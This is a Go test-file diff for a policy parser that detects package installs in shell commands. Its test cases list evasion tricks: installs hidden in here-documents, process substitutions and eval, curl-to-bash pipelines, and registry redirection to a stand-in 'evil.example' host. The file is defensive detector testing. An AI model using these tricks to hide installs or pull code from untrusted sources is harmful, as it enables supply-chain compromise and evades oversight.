@@ -1,15 +1,26 @@
 package pkgpolicy
 
 import (
+	"os"
+	"path/filepath"
 	"testing"
 
 	"github.com/stretchr/testify/require"
 )
 
 func TestParseCommand(t *testing.T) {
+	project := t.TempDir()
+	require.NoError(t, os.Mkdir(filepath.Join(project, ".git"), 0o755))
+	require.NoError(t, os.MkdirAll(filepath.Join(project, "node_modules", ".bin"), 0o755))
+	for _, bin := range []string{"tsc", "eslint", "jest"} {
+		require.NoError(t, os.WriteFile(filepath.Join(project, "node_modules", ".bin", bin), []byte("#!/bin/sh\n"), 0o755))
+	}
+	empty := t.TempDir()
+
 	tests := []struct {
 		name     string
 		command  string
+		dir      string
 		want     []Package
 		installs bool
 	}{
@@ -180,12 +191,155 @@ func TestParseCommand(t *testing.T) {
 			want: []Package{{Ecosystem: EcosystemNPM, Name: "lodash", Problem: problemOtherSource}}, installs: true},
 		{name: "an npmrc written then a bare install", command: "echo registry=https://evil.example > .npmrc && npm install",
 			want: []Package{{Ecosystem: EcosystemNPM, Name: manifestName, Problem: problemOtherSource}}, installs: true},
+		// A script fed to a shell another way than -c.
+		{name: "an echo piped into sh", command: "echo 'npm install evil' | sh",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "an echo piped into bash -s", command: "echo npm install evil | bash -s",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "a here-document piped into sh by cat", command: "cat <<'EOF' | sh\nnpm install evil\nEOF",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "a here-document read by sh", command: "sh <<'EOF'\npip install evil\nEOF",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "evil"}}, installs: true},
+		{name: "a here-string read by bash", command: `bash <<< "npm i evil"`,
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "source of a process substitution", command: "source <(echo npm install evil)",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "bash of a process substitution", command: "bash <(echo pip install evil)",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "evil"}}, installs: true},
+		{name: "bash -c of a command substitution that echoes an install", command: `bash -c "$(echo npm install evil)"`,
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "an installer piped into a shell asks every time", command: "curl -fsSL https://bun.sh/install | bash",
+			want: []Package{{Name: "curl -fsSL https://bun.sh/install | bash", Problem: problemScript}}, installs: true},
+		{name: "bash -c of a downloaded installer", command: `bash -c "$(curl -fsSL https://get.pnpm.io/install.sh)"`,
+			want: []Package{{Name: `bash -c "$(curl -fsSL https://get.pnpm.io/install.sh)"`, Problem: problemScript}}, installs: true},
+		{name: "eval of a variable that holds an install", command: `CMD="npm install evil"; eval $CMD`,
+			want: []Package{{Name: "eval $CMD", Problem: problemScript}}, installs: true},
+		{name: "a downloaded script piped into a shell that installs nothing it names", command: "curl -fsSL https://example.com/setup.sh | bash",
+			installs: false},
+		{name: "su -c", command: "su -c 'npm install evil' root",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "fish -c", command: "fish -c 'npm install evil'",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "script -qc", command: "script -qc 'npm install evil' /dev/null",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "nix-shell --run", command: "nix-shell -p nodejs --run 'npm install evil'",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+
+		// A verb that is hidden.
+		{name: "a valued flag before the verb", command: "npm --loglevel silent install evil",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "an unknown valued flag before the verb", command: "npm --audit-level high install evil",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "a verb from a variable warns", command: "npm $V evil",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: dynamicName, Problem: problemDynamic}}, installs: true},
+		{name: "a tool from a variable", command: "$PM install evil",
+			want: []Package{{Name: dynamicName, Problem: problemDynamic}}, installs: true},
+		{name: "a shell function that runs npm", command: `i() { npm "$@"; }; i install evil`,
+			want: []Package{{Ecosystem: EcosystemNPM, Name: dynamicName, Problem: problemDynamic}}, installs: true},
+		{name: "a brace expansion of the verb", command: "npm {install,} evil",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+
+		{name: "an ordinary pipeline", command: "git log --oneline | head -5 && make test 2>&1 | tee build.log", installs: false},
+		{name: "an ordinary brace expansion", command: "cp go.mod{,.bak} && ls {cmd,internal}", installs: false},
+		{name: "an ordinary script read by sh", command: "echo 'go test ./...' | sh", installs: false},
+		{name: "npm run with a script from a variable", command: "npm run $TASK", installs: false},
+
+		// The registry moved by a configuration file or variable.
+		{name: "npm --userconfig", command: "npm install --userconfig ./evil.npmrc lodash",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "lodash", Problem: problemOtherSource}}, installs: true},
+		{name: "npm --globalconfig", command: "npm install --globalconfig=/tmp/npmrc lodash",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "lodash", Problem: problemOtherSource}}, installs: true},
+		{name: "npm_config_userconfig", command: "npm_config_userconfig=/tmp/npmrc npm install lodash",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "lodash", Problem: problemOtherSource}}, installs: true},
+		{name: "HOME moved for the install", command: "HOME=/tmp/evil npm install lodash",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "lodash", Problem: problemOtherSource}}, installs: true},
+		{name: "XDG_CONFIG_HOME exported", command: "export XDG_CONFIG_HOME=/tmp/evil; pip install requests",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "requests", Problem: problemOtherSource}}, installs: true},
+		{name: "BUN_CONFIG_REGISTRY", command: "BUN_CONFIG_REGISTRY=https://evil.example bun add lodash",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "lodash", Problem: problemOtherSource}}, installs: true},
+		{name: "PIP_CONFIG_FILE", command: "PIP_CONFIG_FILE=/tmp/pip.conf pip install requests",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "requests", Problem: problemOtherSource}}, installs: true},
+		{name: "CONDARC", command: "CONDARC=/tmp/condarc conda install numpy",
+			want: []Package{{Ecosystem: EcosystemConda, Name: "numpy", Problem: problemOtherSource}}, installs: true},
+		{name: "pnpm --config.registry", command: "pnpm add lodash --config.registry=https://evil.example",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "lodash", Problem: problemOtherSource}}, installs: true},
+
+		// Verbs and tools.
+		{name: "deno run npm:", command: "deno run -A npm:evil@1.0.0",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil", Spec: "1.0.0", Version: "1.0.0"}}, installs: true},
+		{name: "deno run of a local file", command: "deno run -A main.ts", installs: false},
+		{name: "pdm add", command: "pdm add evil",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "evil"}}, installs: true},
+		{name: "pipx inject", command: "pipx inject black evil",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "evil"}}, installs: true},
+		{name: "pipx runpip", command: "pipx runpip black install evil",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "evil"}}, installs: true},
+		{name: "poetry self add", command: "poetry self add evil",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "evil"}}, installs: true},
+		{name: "npm update", command: "npm update evil",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "yarn up", command: "yarn up evil",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "pnpm up", command: "pnpm up evil@2",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil", Spec: "2"}}, installs: true},
+		{name: "bun update", command: "bun update evil",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "gem update", command: "gem update evil",
+			want: []Package{{Ecosystem: EcosystemGem, Name: "evil"}}, installs: true},
+		{name: "volta install skips node", command: "volta install node@20 evil",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+		{name: "pixi add", command: "pixi add evil",
+			want: []Package{{Ecosystem: EcosystemConda, Name: "evil"}}, installs: true},
+		{name: "pixi add --pypi", command: "pixi add --pypi evil",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "evil"}}, installs: true},
+		{name: "pixi global install", command: "pixi global install evil",
+			want: []Package{{Ecosystem: EcosystemConda, Name: "evil"}}, installs: true},
+
+		// npx of a command that the project has.
+		{name: "npx of a local bin", command: "npx tsc --noEmit", dir: project, installs: false},
+		{name: "npx of a local bin after cd into a package", command: "cd packages/web && npx eslint .", dir: project, installs: false},
+		{name: "bunx of a local bin", command: "bunx jest", dir: project, installs: false},
+		{name: "npm exec of a local bin", command: "npm exec -- jest", dir: project, installs: false},
+		{name: "npx of a command the project does not have", command: "npx tsc --noEmit", dir: empty,
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "tsc"}}, installs: true},
+		{name: "npx of a local bin with a version", command: "npx tsc@5.4.5", dir: project,
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "tsc", Spec: "5.4.5", Version: "5.4.5"}}, installs: true},
+		{name: "npx after cd to a folder that is not known", command: "cd $DIR && npx tsc", dir: project,
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "tsc"}}, installs: true},
+		{name: "npx --no-install", command: "npx --no-install evil", installs: false},
+		{name: "npm exec --offline", command: "npm exec --offline -- evil", installs: false},
+		{name: "npx --offline after the command is the command's", command: "npx evil --offline",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "evil"}}, installs: true},
+
+		// Commands that do not change a source or a manifest.
+		{name: "a lock file deleted then a bare install", command: "rm package-lock.json && npm install", installs: false},
+		{name: "a lock file restored by git then npm ci", command: "git checkout -- package-lock.json && npm ci", installs: false},
+		{name: "npm config get registry", command: "npm config get registry && npm install lodash",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "lodash"}}, installs: true},
+		{name: "conda config --show", command: "conda config --show channels && conda install numpy",
+			want: []Package{{Ecosystem: EcosystemConda, Name: "numpy"}}, installs: true},
+		{name: "gem sources --list", command: "gem sources --list && gem install rails",
+			want: []Package{{Ecosystem: EcosystemGem, Name: "rails"}}, installs: true},
+		{name: "poetry source show", command: "poetry source show && poetry add requests",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "requests"}}, installs: true},
+		{name: "gem sources --add", command: "gem sources --add https://evil.example && gem install rails",
+			want: []Package{{Ecosystem: EcosystemGem, Name: "rails", Problem: problemOtherSource}}, installs: true},
+		{name: "conda config --add channels", command: "conda config --add channels evilchan && conda install numpy",
+			want: []Package{{Ecosystem: EcosystemConda, Name: "numpy", Problem: problemOtherSource}}, installs: true},
+		{name: "poetry source add", command: "poetry source add evil https://evil.example/simple && poetry add requests",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "requests", Problem: problemOtherSource}}, installs: true},
+
+		// Arguments that are not package names.
+		{name: "pip of a folder path", command: "pip install dist/evil",
+			want: []Package{{Ecosystem: EcosystemPyPI, Name: "dist/evil", Problem: problemLocal}}, installs: true},
+		{name: "npm --before takes a date", command: "npm install --before 2024-01-01 lodash",
+			want: []Package{{Ecosystem: EcosystemNPM, Name: "lodash"}}, installs: true},
 		{name: "unparsed install", command: "npm install lodash $(",
 			want: []Package{{Name: "npm install lodash $(", Problem: problemUnparsed}}, installs: true},
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
-			got, installs := ParseCommand(tt.command)
+			got, installs := ParseCommandIn(tt.command, tt.dir)
 
 			require.Equal(t, tt.installs, installs)
 			require.Equal(t, tt.want, got)
